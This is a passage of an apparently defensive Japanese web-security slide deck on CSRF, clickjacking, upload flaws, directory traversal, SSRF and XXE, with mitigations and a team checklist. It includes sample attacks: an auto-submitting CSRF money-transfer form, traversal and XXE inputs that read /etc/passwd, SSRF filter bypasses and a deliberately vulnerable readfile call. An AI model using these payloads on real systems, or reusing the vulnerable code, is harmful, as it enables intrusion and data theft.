+  <div class="eyebrow">CHAPTER 10 ― 2</div>
+  <h2>クロスサイトリクエストフォージェリ（CSRF）<span class="b-book">📘 書籍</span></h2>
+  <div class="one">罠サイトを見ただけで、<b>ログイン中の正規サイトに対して、被害者の権限でリクエストが送られる</b>。送金・パスワード変更・投稿などが勝手に実行される。</div>
+  <div class="seq" data-diagram="csrf"></div>
+  <div class="cols">
+    <div>
+      <div class="codelabel bad">罠サイトに置かれるHTML（例）</div>
+      <pre class="bad">&lt;form action="https://bank.example/transfer" method="POST"&gt;
+  &lt;input type="hidden" name="to"     value="attacker"&gt;
+  &lt;input type="hidden" name="amount" value="1000000"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit()&lt;/script&gt;</pre>
+    </div>
+    <div>
+      <p class="small" style="margin-top:34px">XSSとの違い：攻撃者のスクリプトは<b>罠サイト上</b>で動いており、正規サイトの画面やレスポンスは読めません。「送らせる」ことしかできない ― だから、<b>罠サイトが知り得ない秘密の値（トークン）</b>で見分けられます。</p>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-csrf2" data-title="10-2 CSRFの対策">
+  <div class="eyebrow">CHAPTER 10 ― 2</div>
+  <h2>CSRFの3つの対策を比較する <span class="b-book">📘 書籍</span></h2>
+  <table class="t">
+    <tr><th style="width:16%">対策</th><th>なぜ守れるか</th><th style="width:34%">弱点・注意点 <span class="b-ext">💡 補足</span></th></tr>
+    <tr><td><b>CSRFトークン</b></td><td>フォームに、セッションと結び付いたランダムなトークンを埋め込み、送信時に照合する。<b>同一オリジンポリシー</b>により罠サイトは正規サイトのページを読めないので、正しいトークンを入れられない。</td><td>状態を変えるすべてのリクエスト（POST・PUT・DELETE）で検証する。トークンをURLに入れない（Refererで漏れる）。XSSがあるとトークンも読まれる。</td></tr>
+    <tr><td><b>SameSite属性</b></td><td>他サイトから始まったリクエストにはCookieを付けない（第7章）。Cookieがないので、ログイン中として処理されない。</td><td><code>Lax</code> ではGETのページ遷移にCookieが付く → <b>GETで状態を変えない</b>。同じサイトのサブドメインからの攻撃や、古いブラウザは防げない。</td></tr>
+    <tr><td><b>Refererのチェック</b></td><td>リクエストの <code>Referer</code> が自サイトのURLかを確認する。罠サイトからのリクエストは罠サイトのURLになる。</td><td>プライバシー設定やプロキシでRefererが<b>送られない</b>ことがある。付いていないときに許可すると抜け道になり、拒否すると正当な利用者が使えない。<code>Origin</code> ヘッダの確認も併用できる。</td></tr>
+  </table>
+  <div class="codelabel good">✓ CSRFトークンの例</div>
+  <pre class="good">&lt;input type="hidden" name="csrf" value="&lt;?= h($_SESSION['csrf'] ??= bin2hex(random_bytes(32))) ?&gt;"&gt;
+<span class="cm">// 受信側</span>
+if (!hash_equals($_SESSION['csrf'] ?? '', $_POST['csrf'] ?? '')) { http_response_code(403); exit; }</pre>
+  <div class="level">
+    <div class="lv-root"><h4>✅ 根本的対策</h4><ul><li>重要な操作にCSRFトークン（またはパスワードの再入力）を求める</li><li>💡 フレームワーク標準のCSRF保護を有効にする</li></ul></div>
+    <div class="lv-mit"><h4>🛟 多層防御</h4><ul><li><code>SameSite=Lax</code> 以上を明示的に指定する</li><li>Referer / Origin のチェック</li></ul></div>
+    <div class="lv-no"><h4>⚠ これだけでは不十分</h4><ul><li>POSTにしたから安全（罠サイトからPOSTを自動送信できる）</li><li>GETで状態を変える処理を残したまま、<code>Lax</code> に頼る</li></ul></div>
+  </div>
+</section>
+
+<section class="slide" id="s-cj" data-title="10-3 クリックジャッキング">
+  <div class="eyebrow">CHAPTER 10 ― 3</div>
+  <h2>クリックジャッキング <span class="b-book">📘 書籍</span></h2>
+  <div class="one">罠サイトの上に、<b>透明にした正規サイト（iframe）</b>を重ねる。利用者は罠サイトのボタンを押しているつもりで、実際は正規サイトのボタンを押している。</div>
+  <div class="cols">
+    <div class="demo" id="demoCj">
+      <div class="title">デモ：正規サイトの透明度を変えてみる</div>
+      <label class="small">正規サイト（iframe）の透明度：<b data-out="op">15%</b>
+        <input type="range" min="0" max="100" value="15" style="width:100%"></label>
+      <div class="ctrl"><span class="seg"><button data-m="atk" class="on-atk">⚔ 対策なし</button><button data-m="def">🛡 frame-ancestors 'none'</button></span></div>
+      <div class="cj-wrap">
+        <div class="cj-trap"><div class="big">🎉 おめでとうございます！</div>あなたは100万人目の訪問者です。<br>下のボタンからプレゼントを受け取ってください。<button type="button">🎁 受け取る</button></div>
+        <div class="cj-real"><div class="bar">🔒 https://sns.example/settings ― ログイン中：あなた</div><b>アカウント設定</b><br><span class="small" style="color:#666">この操作は取り消せません</span><button type="button">アカウントを削除</button></div>
+      </div>
+      <div class="out" data-out="msg" style="font-family:inherit">（「受け取る」を押してみてください）</div>
+    </div>
+    <div>
+      <h3>対策：自サイトを他サイトのフレーム内に表示させない</h3>
+      <pre class="good"><span class="cm"># 従来からの基本的な対策</span>
+X-Frame-Options: <span class="hl-g">DENY</span>           <span class="cm"># どこにも表示させない</span>
+X-Frame-Options: <span class="hl-g">SAMEORIGIN</span>     <span class="cm"># 自サイトだけ許可</span>
+
+<span class="cm"># 現代的な対策（CSP）</span>
+Content-Security-Policy: frame-ancestors <span class="hl-g">'none'</span>
+Content-Security-Policy: frame-ancestors <span class="hl-g">'self' https://partner.example</span></pre>
+      <div class="why">
+        <div><b class="m">X-Frame-Options <span class="b-book">📘</span> / CSP frame-ancestors <span class="b-book">📘</span></b><span class="r">ブラウザが、罠サイトのiframe内でのページ表示を拒否する。重ねる元のページが表示されないので、クリックを横取りできない。</span></div>
+      </div>
+      <p class="small"><span class="b-ext">💡 補足</span> <code>frame-ancestors</code> は許可するサイトを複数指定でき、両方のヘッダがある場合はCSPが優先されます。古いブラウザのために<b>両方を送る</b>のが一般的です。<code>X-Frame-Options: ALLOW-FROM</code> は主要ブラウザでサポートされていないため使いません。ヘッダは<b>ログイン後のすべてのページ</b>で返すようにします。</p>
+    </div>
+  </div>
+</section>
+
+<!-- ============================================================
+     第11章 サーバ本体を掌握する攻撃
+     ============================================================ -->
+<section class="slide chapter" id="s-ch11" data-title="第11章 サーバ本体を掌握する攻撃" data-chapter="1">
+  <div class="num">11</div>
+  <div class="eyebrow">CHAPTER 11</div>
+  <h1>サーバ本体を掌握する攻撃</h1>
+  <p class="lead">サーバ上のファイルを読む・書く、サーバを踏み台にして内部へアクセスする、など。<br>成功すると<b>サーバ全体や社内ネットワーク</b>まで被害が及びます。</p>
+  <div class="cols">
+    <div class="card"><h3>📁 ファイル系</h3>ファイルアップロード（Webシェル）／ディレクトリトラバーサル</div>
+    <div class="card"><h3>🌐 リクエスト・解析系</h3>SSRF（サーバに内部へアクセスさせる）／XXE（XMLの機能でファイルを読む）</div>
+  </div>
+</section>
+
+<section class="slide" id="s-upload" data-title="11-1 ファイルアップロード">
+  <div class="eyebrow">CHAPTER 11 ― 1</div>
+  <h2>ファイルアップロード機能の脆弱性 <span class="b-book">📘 書籍</span></h2>
+  <div class="one">画像のふりをした <code>shell.php</code>（Webシェル）をアップロードし、公開ディレクトリから直接アクセスする。<b>サーバ上でPHPとして実行され</b>、任意のコマンドが実行できてしまう。</div>
+  <div class="seq" data-diagram="upload"></div>
+</section>
+
+<section class="slide" id="s-upload2" data-title="11-1 アップロードの対策">
+  <div class="eyebrow">CHAPTER 11 ― 1</div>
+  <h2>ファイルアップロードの対策と「なぜ守れるか」</h2>
+  <div class="cols">
+    <div class="why">
+      <div><b class="m">① アップロード先でPHPを実行させない <span class="b-book">📘</span></b><span class="r">ファイルの中身がPHPのコードでも、実行されなければただのテキスト。<b>中身のチェックをすり抜けた場合の最後の砦</b>になる。</span><span class="small">💡 ドキュメントルートの外に保存して、スクリプト経由でダウンロードさせるのが確実です。</span></div>
+      <div><b class="m">② ファイル名をそのまま使わない <span class="b-book">📘</span></b><span class="r">サーバが生成したランダムな名前（＋許可した拡張子）で保存する。<code>../</code> を含む名前、<code>.php</code>・<code>a.php.jpg</code> のような二重拡張子、既存ファイルの上書きを防げる。</span></div>
+      <div><b class="m">③ 厳密なチェック <span class="b-book">📘</span></b><span class="r"><b>拡張子</b>を許可リストで確認し、<b>マジックナンバー</b>（ファイル先頭のバイト列）で中身が本当にその形式かを確認する。<code>Content-Type</code> ヘッダは送信者が自由に偽装できるので信用しない。</span></div>
+    </div>
+    <div>
+      <table class="t small">
+        <tr><th>形式</th><th>マジックナンバー（先頭のバイト）</th></tr>
+        <tr><td>PNG</td><td class="mono">89 50 4E 47 0D 0A 1A 0A</td></tr>
+        <tr><td>JPEG</td><td class="mono">FF D8 FF</td></tr>
+        <tr><td>GIF</td><td class="mono">47 49 46 38（"GIF8"）</td></tr>
+        <tr><td>PDF</td><td class="mono">25 50 44 46（"%PDF"）</td></tr>
+      </table>
+      <pre class="good">$ext = ['image/png' =&gt; 'png', 'image/jpeg' =&gt; 'jpg'];
+$mime = (new finfo(FILEINFO_MIME_TYPE))-&gt;file($_FILES['f']['tmp_name']);
+if (!isset($ext[$mime])) exit('不正なファイル');
+$name = bin2hex(random_bytes(16)) . '.' . $ext[$mime];
+move_uploaded_file($_FILES['f']['tmp_name'], <span class="hl-g">'/var/app-data/uploads/'</span> . $name);
+<span class="cm">// ↑ ドキュメントルートの外</span></pre>
+      <p class="small warn">⚠ マジックナンバーだけでは不十分：<code>GIF89a&lt;?php …</code> のように、<b>正しいヘッダとPHPコードを両方持つファイル</b>（ポリグロット）を作れます。だから①の「実行させない」が必須です。</p>
+    </div>
+  </div>
+  <div class="level">
+    <div class="lv-root"><h4>✅ 根本的対策</h4><ul><li>アップロード先で実行させない（ドキュメントルートの外に保存）</li><li>ランダムなファイル名＋拡張子の許可リスト</li></ul></div>
+    <div class="lv-mit"><h4>🛟 多層防御</h4><ul><li>マジックナンバーの確認、サイズの上限</li><li>💡 配信時に <code>X-Content-Type-Options: nosniff</code>、必要に応じて <code>Content-Disposition: attachment</code>（HTMLやSVGによるXSSを防ぐ）</li></ul></div>
+    <div class="lv-no"><h4>⚠ これだけでは不十分</h4><ul><li>拡張子、<code>Content-Type</code>、マジックナンバーの<b>どれか1つ</b>だけのチェック</li><li><code>.php</code> を拒否するだけ（<code>.phtml</code>、<code>.phar</code> など、実行される拡張子は他にもある）</li></ul></div>
+  </div>
+</section>
+
+<section class="slide" id="s-traversal" data-title="11-2 ディレクトリトラバーサル">
+  <div class="eyebrow">CHAPTER 11 ― 2</div>
+  <h2>ディレクトリトラバーサル <span class="b-book">📘 書籍</span></h2>
+  <div class="one">ファイル名を受け取ってファイルを読む処理に <code>../</code>（1つ上のディレクトリ）を混ぜ、<b>本来公開していないファイル</b>（設定ファイル、パスワードファイルなど）を読み出す。</div>
+  <div class="cols">
+    <div class="demo" id="demoTrav">
+      <div class="title">デモ：<code>/download.php?file=…</code></div>
+      <pre style="margin:0 0 8px">readfile('/var/www/app/files/' . $_GET['file']);</pre>
+      <input type="text" value="../../../../etc/passwd" aria-label="fileの値">
+      <div class="presets"><span>例：</span>
+        <button data-v="report.pdf">report.pdf（通常）</button>
+        <button data-v="../../../../etc/passwd">../../../../etc/passwd</button>
+        <button data-v="../config/database.php">../config/database.php</button>
+      </div>
+      <div class="ctrl"><span class="seg"><button data-m="atk" class="on-atk">⚔ 対策なし</button><button data-m="def">🛡 basename() でファイル名だけ取り出す</button></span></div>
+      <div class="out" data-out="res"></div>
+      <div class="verdict" data-out="verdict"></div>
+    </div>
+    <div>
+      <div class="why">
+        <div><b class="m">サニタイジング：ファイル名だけを取り出す <span class="b-book">📘</span></b><span class="r"><code>basename()</code> でディレクトリ部分を捨てると、<code>../</code> が何個あってもファイル名だけになり、決められたディレクトリの外を指せなくなる。</span>
+<pre class="good" style="font-size:13px">$file = <span class="hl-g">basename</span>($_GET['file']);   <span class="cm">// "../../etc/passwd" → "passwd"</span>
+readfile('/var/www/app/files/' . $file);</pre></div>
+        <div style="border-left-color:var(--warn)"><b class="m">💡 さらに堅くする方法</b> <span class="b-ext">補足</span>
+          <span class="small">
+            ・<b>IDとファイルの対応表</b>を使い、利用者にはファイル名を渡させない（<code>?id=12</code> → DBでパスを引く）<br>
+            ・<code>realpath()</code> で正規化した結果が、許可したディレクトリで始まるかを確認する<br>
+            ・<code>%2e%2e%2f</code>（URLエンコード）や <code>..\</code>（Windows）など、表記の揺れに注意。<b>文字列置換で <code>../</code> を消す</b>方法は、<code>....//</code> のような入力で突破される
+          </span></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-ssrf" data-title="11-3 SSRF">
+  <div class="eyebrow">CHAPTER 11 ― 3</div>
+  <h2>サーバサイドリクエストフォージェリ（SSRF）<span class="b-book">📘 書籍</span></h2>
+  <div class="one">「URLを指定して画像を取り込む」「Webhookの送信先を登録する」などの機能で、<b>サーバに内部ネットワークへアクセスさせる</b>。外部からは届かない管理画面やクラウドのメタデータにアクセスできてしまう。</div>
+  <div class="seq" data-diagram="ssrf"></div>
+</section>
+
+<section class="slide" id="s-ssrf2" data-title="11-3 SSRFの対策">
+  <div class="eyebrow">CHAPTER 11 ― 3</div>
+  <h2>SSRFの対策：アクセスできる宛先を必要なものだけに制限する <span class="b-book">📘 書籍</span></h2>
+  <div class="cols">
+    <div class="why">
+      <div><b class="m">アクセスできるURL・宛先を許可リストで限定する <span class="b-book">📘</span></b><span class="r">サーバが外部にアクセスする先を「連携先のAPIだけ」などに限定すれば、攻撃者が内部のアドレスを指定しても<b>サーバ自身が接続しない</b>。</span></div>
+      <div style="border-left-color:var(--warn)"><b class="m">💡 実装時の落とし穴</b> <span class="b-ext">補足</span>
+        <span class="small">
+          ・<b>拒否リスト（<code>127.0.0.1</code> を禁止…）は破られやすい</b>：<code>http://2130706433/</code>（10進数）、<code>http://[::1]/</code>（IPv6）、内部IPに解決されるドメイン名などがある<br>
+          ・<b>リダイレクト</b>：許可した外部サイトが内部のURLへリダイレクトする → 自動でリダイレクトをたどらない<br>
+          ・<b>DNSリバインディング</b>：チェック時と接続時で名前解決の結果が変わる → 名前解決後のIPを検証し、そのIPに接続する<br>
+          ・<code>file://</code>・<code>gopher://</code> など、http(s)以外のスキームを禁止する
+        </span></div>
+    </div>
+    <div>
+      <div class="card">
+        <b>☁ クラウド環境での典型的な被害</b> <span class="b-ext">補足</span>
+        <p class="small">AWSなどのインスタンスメタデータ（<code>http://169.254.169.254/</code>）からは、<b>そのサーバに付与された一時的な認証情報</b>を取得できます。SSRFでこれを盗まれると、クラウド上の他のリソースまで操作される恐れがあります。</p>
+        <p class="small">→ AWSなら <b>IMDSv2を必須</b>にします（事前にPUTでトークンを取得する必要があり、単純なSSRFでは取得しにくい）。インスタンスに付与する権限も最小限にします。</p>
+      </div>
+      <div class="level" style="grid-template-columns:1fr">
+        <div class="lv-root"><h4>✅ 根本的対策</h4>宛先の許可リスト（アプリ側）＋ 💡 ネットワーク側で外向きの通信を制限する</div>
+        <div class="lv-mit"><h4>🛟 被害軽減策</h4>💡 IMDSv2の必須化、サーバ権限の最小化、取得結果をそのまま返さない</div>
+        <div class="lv-no"><h4>⚠ これだけでは不十分</h4>内部IPの拒否リストだけ／名前解決前の文字列チェックだけ</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-xxe" data-title="11-4 XXE">
+  <div class="eyebrow">CHAPTER 11 ― 4</div>
+  <h2>XML External Entity（XXE）<span class="b-book">📘 書籍</span></h2>
+  <div class="one">XMLの<b>外部実体（外部エンティティ）</b>という機能を悪用し、XMLを解析するサーバに<b>ローカルファイルや内部URLを読み込ませる</b>。</div>
+  <div class="seq" data-diagram="xxe"></div>
+  <div class="cols">
+    <div>
+      <div class="codelabel bad">攻撃者が送るXML</div>
+      <pre class="bad">&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE user [
+  &lt;!ENTITY <span class="hl-a">xxe</span> SYSTEM "<span class="hl-a">file:///etc/passwd</span>"&gt;
+]&gt;
+&lt;user&gt;&lt;name&gt;<span class="hl-a">&amp;xxe;</span>&lt;/name&gt;&lt;/user&gt;</pre>
+      <p class="small"><code>&amp;xxe;</code> の位置に <code>/etc/passwd</code> の中身が展開され、「名前」として画面に表示されたり保存されたりする。<code>SYSTEM "http://内部サーバ/"</code> にすれば SSRF にもなる。</p>
+      <div class="codelabel bad">✗ 危険なオプション（PHP）</div>
+      <pre class="bad">simplexml_load_string($xml, 'SimpleXMLElement', <span class="hl-a">LIBXML_NOENT</span>);</pre>
+      <div class="codelabel good">✓ オプションを付けない（外部実体を展開しない）</div>
+      <pre class="good">simplexml_load_string($xml);   <span class="cm">// libxml2 2.9 以降は既定で外部実体を読み込まない</span></pre>
+    </div>
+    <div>
+      <div class="why">
+        <div><b class="m">外部から受け取るXMLでは外部実体を展開しない <span class="b-book">📘</span></b><span class="r">実体を展開しなければ、<code>&amp;xxe;</code> はただの文字列（または解析エラー）になり、ファイルを読みに行く処理が起きない。</span></div>
+        <div style="border-left-color:var(--warn)"><b class="m"><code>LIBXML_NOENT</code> を安易に指定しない <span class="b-book">📘</span></b><span class="r">名前は「NO ENTity」に見えるが、意味は<b>「実体を置換する」</b>。付けると外部実体が展開される。</span></div>
+      </div>
+      <p class="small"><span class="b-ext">💡 補足</span> SVG画像や Office ファイル（docx・xlsx）の中身もXMLです。「XMLを受け付けていない」つもりでも、アップロード機能から入り込むことがあります。他の言語（Java など）では、既定で外部実体が有効なパーサもあるので、DTDを無効にする設定を確認しましょう。実体の入れ子で大量のメモリを使わせる「Billion Laughs攻撃（DoS）」にも注意が必要です。</p>
+    </div>
+  </div>
+</section>
+
+<!-- ============================================================
+     まとめ
+     ============================================================ -->
+<section class="slide chapter" id="s-sum" data-title="まとめ" data-chapter="1">
+  <div class="num">✓</div>
+  <div class="eyebrow">SUMMARY</div>
+  <h1>まとめ</h1>
+  <div class="cols3">
+    <div class="card"><h3>① 境界を守る</h3>インジェクションもXSSも、<b>データがコードとして解釈される</b>ことが原因。プレースホルダ・エスケープ・安全なAPIで「データの枠」を守る。</div>
+    <div class="card"><h3>② 本人確認の鍵を守る</h3>セッションIDは<b>パスワードと同じくらい重要</b>。盗ませない（属性・HTTPS）、推測させない、使わせない（再発行）、長持ちさせない。</div>
+    <div class="card"><h3>③ 多層で守る</h3>根本的対策を必ず行ったうえで、CSP・WAF・最小権限などの<b>保険</b>を重ねる。保険は根本的対策の代わりにはならない。</div>
+  </div>
+</section>
+
+<section class="slide" id="s-table" data-title="攻撃と対策の対応表">
+  <div class="eyebrow">SUMMARY</div>
+  <h2>攻撃と対策の対応表</h2>
+  <table class="t" style="font-size:14px">
+    <tr><th style="width:20%">攻撃</th><th>✅ 根本的対策</th><th>🛟 被害軽減策・多層防御</th></tr>
+    <tr><td>JSによるCookie窃取</td><td>XSSを作らない</td><td>HttpOnly、CSP</td></tr>
+    <tr><td>罠サイト経由のCookie送信／CSRF</td><td>CSRFトークン、GETで状態を変えない</td><td>SameSite（Strict / Lax）、Referer・Originのチェック</td></tr>
+    <tr><td>Refererからの漏えい</td><td>URLにセッションIDを入れない（Cookieで管理）</td><td>💡 Referrer-Policy</td></tr>
+    <tr><td>JWTの窃取</td><td>💡 XSS対策、厳格な検証</td><td>💡 短い有効期限＋ローテーション、HttpOnly Cookie、失効リスト</td></tr>
+    <tr><td>セッションハイジャック全般</td><td>HTTPS＋Secure、HttpOnly、予測困難なID</td><td>短めの有効期限</td></tr>
+    <tr><td>セッションフィクセーション</td><td>ログイン直後にIDを再発行し、古いIDを破棄</td><td>💡 URLのIDを受け付けない、strict mode</td></tr>
+    <tr><td>SQLインジェクション</td><td>静的プレースホルダ</td><td>エスケープ処理、エラーを表示しない、💡 DB権限の最小化</td></tr>
+    <tr><td>OSコマンドインジェクション</td><td>OSコマンドを呼ばない、許可リストによる検証</td><td>権限の最小化</td></tr>
+    <tr><td>HTTPヘッダインジェクション</td><td>改行コードを削除、最新の言語・FW</td><td>―</td></tr>
+    <tr><td>XSS</td><td>出力時のエスケープ、安全なDOM操作、URLの確認</td><td>CSP、WAF、HttpOnly</td></tr>
+    <tr><td>クリックジャッキング</td><td>X-Frame-Options、CSP frame-ancestors</td><td>💡 重要な操作に確認画面を挟む</td></tr>
+    <tr><td>ファイルアップロード</td><td>実行させない、ファイル名をそのまま使わない</td><td>拡張子とマジックナンバーの確認</td></tr>
+    <tr><td>ディレクトリトラバーサル</td><td>basename等でファイル名だけを使う、💡 IDとの対応表</td><td>💡 realpathで範囲を確認、実行ユーザの権限を最小化</td></tr>
+    <tr><td>SSRF</td><td>宛先を許可リストで制限</td><td>💡 外向き通信の制限、IMDSv2</td></tr>
+    <tr><td>XXE</td><td>外部実体を展開しない（LIBXML_NOENTを付けない）</td><td>💡 可能ならJSONなどを使う</td></tr>
+  </table>
+</section>
+
+<section class="slide" id="s-check" data-title="チームのセルフチェックリスト">
+  <div class="eyebrow">SUMMARY</div>
+  <h2>チームで使えるセルフチェックリスト</h2>
+  <p class="small">自分たちのサービスで確認してみましょう（チェックした内容はこのブラウザに保存されます）。</p>
+  <div class="meter"><div id="checkMeter"></div></div>
+  <div class="cols check" id="checklist">
+    <div>
+      <label><input type="checkbox"> <span>全ページをHTTPSで配信し、セッションCookieに <code>Secure</code>・<code>HttpOnly</code>・<code>SameSite</code> を明示している <span class="tag">7・8章</span></span></label>
+      <label><input type="checkbox"> <span>セッションIDをURLに含めていない <span class="tag">7章</span></span></label>
+      <label><input type="checkbox"> <span>JWTを使う場合、有効期限・失効・保存場所・アルゴリズムの固定を決めている <span class="tag">7章</span></span></label>
+      <label><input type="checkbox"> <span>セッション管理はフレームワーク標準の機構を使っている（IDを自作していない） <span class="tag">8章</span></span></label>
+      <label><input type="checkbox"> <span>ログイン直後（と権限変更時）にセッションIDを再発行している <span class="tag">8章</span></span></label>
+      <label><input type="checkbox"> <span>無操作タイムアウトと、ログアウト時のサーバ側セッション破棄がある <span class="tag">8章</span></span></label>
+      <label><input type="checkbox"> <span>すべてのSQLがプレースホルダ（またはそれを使うORM）経由になっている <span class="tag">9章</span></span></label>
+      <label><input type="checkbox"> <span>本番環境で詳細なエラーメッセージを表示していない <span class="tag">9章</span></span></label>
+    </div>
+    <div>
+      <label><input type="checkbox"> <span>OSコマンドの呼び出し箇所を把握し、なくせるものはなくした <span class="tag">9章</span></span></label>
+      <label><input type="checkbox"> <span>テンプレートは自動でエスケープし、<code>innerHTML</code>・<code>v-html</code> などの使用箇所をレビューしている <span class="tag">10章</span></span></label>
+      <label><input type="checkbox"> <span>利用者が入力したURLは <code>http(s)</code> だけを許可している <span class="tag">10章</span></span></label>
+      <label><input type="checkbox"> <span>CSP（まずはReport-Onlyからでも）を導入している <span class="tag">10章</span></span></label>
+      <label><input type="checkbox"> <span>状態を変更するリクエストでCSRFトークンを検証している <span class="tag">10章</span></span></label>
+      <label><input type="checkbox"> <span><code>frame-ancestors</code> / <code>X-Frame-Options</code> を返している <span class="tag">10章</span></span></label>
+      <label><input type="checkbox"> <span>アップロードしたファイルはドキュメントルートの外に、ランダムな名前で保存している <span class="tag">11章</span></span></label>
+      <label><input type="checkbox"> <span>サーバからの外部アクセスとXML解析箇所を洗い出し、宛先を制限・外部実体を無効にしている <span class="tag">11章</span></span></label>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-ref" data-title="参考資料">
+  <div class="eyebrow">REFERENCES</div>
+  <h2>参考資料と次の一歩</h2>
+  <div class="cols">
+    <div class="card">
+      <h3>📚 参考資料</h3>
+      <ul class="tight">
+        <li>紹介した書籍：<a href="https://gihyo.jp/book/2026/978-4-297-16007-4" target="_blank" rel="noopener noreferrer">gihyo.jp 978-4-297-16007-4</a>（第7〜11章）</li>
+        <li>IPA「安全なウェブサイトの作り方」</li>
+        <li>OWASP Top 10 ／ OWASP Cheat Sheet Series（XSS、CSRF、SSRF、Session Management など）</li>
+        <li>MDN Web Docs（Set-Cookie、Content-Security-Policy、X-Frame-Options）</li>
+      </ul>
+      <p class="small">💡 補足のパートは一般的な知識をもとにまとめたものです。実際に設定するときは、使っている言語・フレームワーク・ブラウザの最新ドキュメントで確認してください。</p>
+    </div>
+    <div class="card">
+      <h3>🚀 次の一歩</h3>
+      <ul class="tight">
+        <li>セルフチェックリストで、<b>未対応の項目を1つ</b>選んでチケット化する</li>
+        <li>コードレビューの観点に「出力箇所」「SQL」「外部コマンド・外部アクセス」を追加する</li>
+        <li>自分たちの管理する検証環境で、脆弱性診断ツールを試してみる</li>
+      </ul>
+    </div>
+  </div>
+  <p style="margin-top:40px;font-size:28px;font-weight:700;text-align:center">ご清聴ありがとうございました 🙏</p>
+</section>
+
+</main>
+<footer class="pager">
+  <button id="btnPrev" title="前へ (←)">‹</button>
+  <span id="counter">1 / 1</span>
+  <button id="btnNext" title="次へ (→)">›</button>
+</footer>
+
+<script>
+'use strict';
+/* ============================================================
+   シーケンス図の定義
+   f/t: 送信元/送信先の登場人物の番号（同じ番号なら、その場での処理）
+   l: 攻撃時のラベル / d: 対策後に差し替えるラベル
+   a: 攻撃者による（攻撃の）ステップ
+   x: 対策後にこのステップで攻撃が止まる場合の理由（以降のステップは薄く表示する）
+   only: 'def' なら対策後の表示だけに出す
+   ============================================================ */
+const DIAGRAMS = {
+  session: {
+    actors: ['ブラウザ', 'Webサーバ'],
+    steps: [
+      { f: 0, t: 1, l: 'POST /login（ID・パスワード）' },
+      { f: 1, t: 1, l: '認証OK → セッションIDを発行して保存' },
+      { f: 1, t: 0, l: 'Set-Cookie: SID=7f3a9c…' },
+      { f: 0, t: 1, l: 'GET /mypage  Cookie: SID=7f3a9c…' },
+      { f: 1, t: 1, l: 'SIDから「誰か」を特定' },
+      { f: 1, t: 0, l: 'Aさんのマイページ' },
+    ],
+    noDef: true,
+    capA: '2回目以降は、ブラウザがCookieを自動で送る。サーバはSIDだけを見て本人と判断する。',
+  },
+  httponly: {
+    actors: ['攻撃者', '被害者ブラウザ', 'Webサーバ'],
+    steps: [
+      { f: 0, t: 1, l: 'XSSの罠を踏ませる（スクリプトが混入）', a: 1 },
+      { f: 1, t: 1, l: 'スクリプトが document.cookie を読む', a: 1, x: 'HttpOnly のCookieは document.cookie に出てこない' },
+      { f: 1, t: 0, l: 'Cookie（SID）を攻撃者へ送信', a: 1 },
+      { f: 0, t: 2, l: '盗んだSIDを付けてアクセス', a: 1 },
+      { f: 2, t: 0, l: '被害者としてログイン状態', a: 1 },
+    ],
+    capA: 'スクリプトがCookieを読み、外部に送る。攻撃者はそのSIDで被害者になりすます。',
+    capD: 'Cookieはリクエストには付くが、JavaScriptからは読めない。持ち出すものがない。',
+  },
+  samesite: {
+    actors: ['被害者ブラウザ', '罠サイト', 'Webサーバ（正規）'],
+    steps: [
+      { f: 0, t: 2, l: '（事前に）正規サイトにログイン済み' },
+      { f: 0, t: 1, l: '罠サイトを開く' },
+      { f: 1, t: 0, l: '正規サイト宛てのリンク／フォームを仕込む', a: 1 },
+      { f: 0, t: 2, l: 'リクエスト ＋ Cookie（SID）が自動で付く', a: 1, x: 'SameSite=Strict → 別サイト発なのでCookieを付けない' },
+      { f: 2, t: 2, l: 'ログイン中の本人として処理（投稿・設定変更…）', a: 1 },
+    ],
+    capA: 'ブラウザは「どこから来たリクエストか」に関係なく、宛先のCookieを付ける。',
+    capD: 'Cookieなしで届くので、サーバ側では未ログインのリクエストとして扱われる。',
+  },
+  referer: {
+    actors: ['被害者ブラウザ', 'Webサーバ（正規）', '外部サイト', '攻撃者'],
+    steps: [
+      { f: 0, t: 1, l: 'ログイン' },
+      { f: 1, t: 0, l: '/mypage?sid=7f3a9c… を返す', a: 1, d: 'SIDはCookieで返す（URLに入れない）' },
+      { f: 0, t: 2, l: 'リンクをクリック（Referer付き）', a: 1, x: 'URLにSIDがないので、Refererにも載らない' },
+      { f: 2, t: 3, l: 'アクセスログからSIDを入手', a: 1 },
+      { f: 3, t: 1, l: '盗んだSIDでなりすまし', a: 1 },
+    ],
+    capA: 'Referer: https://site.example/mypage?sid=7f3a9c… がリンク先に送られ、ログに残る。',
+    capD: 'Refererに含まれるのはURLだけ。SIDがURLになければ漏れない。',
+  },
+  jwt: {
+    actors: ['攻撃者', '被害者ブラウザ', 'APIサーバ'],
+    steps: [
+      { f: 1, t: 2, l: 'ログイン' },
+      { f: 2, t: 1, l: 'JWTを発行（署名・有効期限付き）' },
+      { f: 1, t: 1, l: 'localStorage に保存', a: 1, d: 'HttpOnly Cookie に保存' },
+      { f: 0, t: 1, l: 'XSSなどでスクリプトを実行', a: 1 },
+      { f: 1, t: 0, l: 'JWTを読み出して送信', a: 1, x: 'JavaScriptからは読めない' },
+      { f: 0, t: 2, l: 'Authorization: Bearer 盗んだJWT', a: 1 },
+      { f: 2, t: 0, l: '署名は正しいので受理（期限まで有効）', a: 1 },
+      { f: 2, t: 2, l: '仮に盗まれても：期限15分・失効リストで拒否', only: 'def' },
+    ],
+    capA: 'サーバは署名しか見ないので、盗まれたJWTを本人のものと区別できない。',
+    capD: '盗まれにくい保存場所と、短い有効期限・失効の仕組みを組み合わせる。',
+  },
+  fixation: {
+    actors: ['攻撃者', '被害者ブラウザ', 'Webサーバ'],
+    steps: [
+      { f: 0, t: 2, l: 'サイトにアクセスしてSIDを取得（SID=X）', a: 1 },
+      { f: 0, t: 1, l: '罠URLなどで SID=X を被害者に使わせる', a: 1 },
+      { f: 1, t: 2, l: 'SID=X のままログイン' },
+      { f: 2, t: 2, l: 'SID=X に「被害者」を紐付け', a: 1, d: '認証成功 → SIDを Y に再発行、Xは破棄' },
+      { f: 0, t: 2, l: 'SID=X でアクセス', a: 1, x: 'X はもう存在しない → 未ログイン扱い' },
+      { f: 2, t: 0, l: '被害者としてログイン状態', a: 1 },
+    ],
+    capA: '攻撃者は最初からSIDを知っている。被害者がログインした時点で、そのSIDが有効になる。',
